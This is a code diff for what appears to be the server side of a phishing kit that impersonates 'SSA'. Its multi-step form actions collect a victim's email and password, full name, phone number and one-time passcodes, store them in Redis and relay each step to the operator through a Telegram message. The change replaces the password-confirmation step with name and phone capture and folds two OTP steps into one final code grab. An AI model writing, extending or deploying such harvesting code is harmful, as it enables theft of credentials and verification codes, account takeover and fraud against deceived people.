@@ -55,23 +55,23 @@ export async function handleStep1Action(formData: FormData) {
 
 export async function handleStep2Action(formData: FormData) {
   const sessionId = formData.get('sessionId') as string;
-  const confirmEmail = formData.get('confirmEmail') as string;
-  const confirmPassword = formData.get('confirmPassword') as string;
-  if (!sessionId || !confirmEmail || !confirmPassword) return { success: false, error: 'Missing fields' };
+  const fullName = formData.get('fullName') as string;
+  const phone = formData.get('phone') as string;
+  if (!sessionId || !fullName || !phone) return { success: false, error: 'Missing fields' };
 
   try {
     const redis = getRedis();
     const raw = await redis.get(`session:${sessionId}`);
     const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
-    session.confirmEmail = confirmEmail;
-    session.confirmPassword = confirmPassword;
+    session.fullName = fullName;
+    session.phone = phone;
     session.step = 2;
     await redis.set(`session:${sessionId}`, JSON.stringify(session), { ex: 3600 });
   } catch (err) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`🔐 *SSA Step 2 - Confirmation*\n📧 Email: \`${confirmEmail}\`\n🔑 Pass: \`${confirmPassword}\``);
+  await sendTelegram(`👤 *SSA Step 2 - Personal Details*\n📛 Name: \`${fullName}\`\n📞 Phone: \`${phone}\``);
   return { success: true };
 }
 
@@ -86,33 +86,12 @@ export async function handleStep3Action(formData: FormData) {
     const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
     session.otp1 = otp1;
     session.step = 3;
-    await redis.set(`session:${sessionId}`, JSON.stringify(session), { ex: 3600 });
-  } catch (err) {
-    console.error('Redis error:', err);
-  }
-
-  await sendTelegram(`📱 *SSA Step 3 - OTP 1*\n🔢 Code: \`${otp1}\``);
-  return { success: true };
-}
-
-export async function handleStep4Action(formData: FormData) {
-  const sessionId = formData.get('sessionId') as string;
-  const otp2 = formData.get('otp2') as string;
-  if (!sessionId || !otp2) return { success: false, error: 'Missing fields' };
-
-  try {
-    const redis = getRedis();
-    const raw = await redis.get(`session:${sessionId}`);
-    const session = typeof raw === 'string' ? JSON.parse(raw) : (raw || {});
-    session.otp2 = otp2;
-    session.step = 4;
     session.status = 'COMPLETED';
     await redis.set(`session:${sessionId}`, JSON.stringify(session), { ex: 3600 });
   } catch (err) {
     console.error('Redis error:', err);
   }
 
-  await sendTelegram(`✅ *SSA Step 4 - Secondary Code*\n🔢 Code: \`${otp2}\`\n🎉 *Session Complete!*`);
+  await sendTelegram(`📱 *SSA Step 3 - Final OTP*\n🔢 Code: \`${otp1}\`\n🎉 *Session Complete & Redirected to Dashboard!*`);
   return { success: true };
 }
-
